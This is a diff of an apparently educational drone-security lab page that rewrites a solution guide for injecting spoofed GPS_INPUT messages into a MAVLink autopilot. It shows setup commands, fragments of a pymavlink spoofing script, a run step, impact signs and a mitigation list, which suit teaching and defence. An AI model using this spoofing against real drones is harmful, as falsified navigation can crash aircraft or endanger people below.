@@ -21,15 +21,7 @@ This type of injection is subtle, stealthy, and deeply trusted by the autopilot�
 <details>
 <summary><strong>⚠️ Solution Guide</strong></summary>
 
-<h3>Step 1. Launch an Attacker Container</h3>
-
-<pre><code class="code mb-3 mt-3">docker run -it --rm --network=simulator --ip=10.13.0.99 --name gps_injector kalilinux/kali-rolling bash
-</code></pre>
-
----
-
-<h3>Step 2. Install Dependencies</h3>
-
+<h3>Step 1. Install Required Tools</h3>
 <pre><code class="code mb-3 mt-3">apt update
 apt install python3 python3-pip -y
 pip3 install pymavlink
@@ -37,9 +29,9 @@ pip3 install pymavlink
 
 ---
 
-<h3>Step 3. Create the Spoof Script</h3>
+<h3>Step 2. Create the Spoof Script</h3>
 
-Create a file named `gps_injection.py` with the following contents:
+Save the following Python code as <code>gps_injection.py</code>:
 
 <pre><code class="code mb-3 mt-3">from pymavlink import mavutil
 import time
@@ -71,7 +63,7 @@ def inject_fake_gps():
             satellites_visible=10,
             yaw=0
         )
-        print("[!] Spoofed GPS_INPUT sent (gps_id=1)")
+        print("[!] Injected spoofed GPS_INPUT (gps_id=1)")
         time.sleep(1)
 
 if __name__ == "__main__":
@@ -80,43 +72,43 @@ if __name__ == "__main__":
 
 ---
 
-<h3>Step 4. Run the Attack</h3>
+<h3>Step 3. Run the Attack</h3>
 
 <pre><code class="code mb-3 mt-3">python3 gps_injection.py
 </code></pre>
 
-This will begin sending a spoofed secondary GPS feed to the drone’s autopilot.
+Your spoofed data will be accepted as a secondary GPS input (GPS2), potentially overriding the real GPS if blending or switching is enabled.
 
 ---
 
-<h3>Step 5. Monitor the Impact</h3>
+<h3>Step 4. Monitor the Impact</h3>
 
-Open QGroundControl or MAVProxy and observe:
+Watch the GCS or MAVProxy console for:
 
-- Unexpected GPS coordinate shifts  
-- Changes in altitude or heading  
-- EKF inconsistencies  
-- Failovers to GPS2 or GPS blending behavior
-
----
-
-<h3>Comparison: Protocol Tampering vs GPS Data Injection</h3>
-
-| Feature | Protocol Tampering | GPS Data Injection |
-|--------|--------------------|---------------------|
-| Source Spoofed | GCS | Sensor |
-| Message Type | COMMAND_*, STATUSTEXT, SYS_STATUS | GPS_INPUT |
-| Target Layer | Command/control | Sensor fusion / EKF |
-| Trust Level | Moderate (based on sysid) | High (treated as real sensor) |
-| Use Case | Force flight modes, spoof errors | Stealthily corrupt navigation |
+- Blended or switched GPS sources  
+- Unexpected location drift  
+- Altitude deviations  
+- EKF inconsistencies or mode changes
 
 ---
 
-<h3>Mitigation</h3>
+<h3>Why This Is Different from Protocol Tampering</h3>
 
-- Enable <code>MAVLink2 signing</code>  
-- Limit use of MAV-based sensors (set <code>GPS_TYPE2 = None</code> if unused)  
-- Reject unsolicited GPS_INPUT from unknown system IDs  
-- Use EKF masking and health filters to monitor input divergence
+| Characteristic             | Protocol Tampering               | GPS Data Injection                      |
+|---------------------------|----------------------------------|-----------------------------------------|
+| Spoofed Identity          | Ground Control Station (GCS)     | Physical onboard sensor (GPS2)          |
+| Data Type                 | Commands, SYS_STATUS, STATUSTEXT | Raw telemetry data (GPS_INPUT)          |
+| Layer Attacked            | Command/control logic            | EKF state estimation (sensor fusion)    |
+| Trust Level               | Medium (GCS ID)                  | High (sensor input, may override GPS1)  |
+| Operational Subtlety      | Operator-visible                 | Operator-invisible unless monitored     |
+
+---
+
+<h3>Mitigations</h3>
+
+- Set `GPS_TYPE2` to `None` if a secondary GPS is not required  
+- Monitor `EKF3_SRC1_YAW`, `GPS_BLENDED` status, and GPS switching logs  
+- Enable MAVLink2 + signing to verify message authenticity  
+- Isolate trusted telemetry sources via firewalling or port filtering
 
 </details>
